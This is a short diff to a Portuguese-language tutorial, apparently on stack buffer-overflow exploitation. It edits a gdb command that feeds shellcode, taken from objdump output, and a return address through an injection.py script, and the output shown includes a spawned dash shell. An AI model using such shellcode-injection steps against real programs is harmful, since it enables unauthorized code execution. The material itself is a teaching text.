@@ -634,7 +634,7 @@ term@sec$ ./injection.py 42 50ddffffff7f `objdump -d shell | ./extract.awk` | xx
 Agora basta reproduzir o comando dentro do *debugger*.
 
 ```gdb
-(gdb) run $(./injection.py 520 "50ddffffff7f" `objdump -d shell | ./extract.awk`)
+(gdb) run $(./injection.py 520 50ddffffff7f `objdump -d shell | ./extract.awk`)
 [...]
 process 9404 is executing new program: /usr/bin/dash
 $ id -u
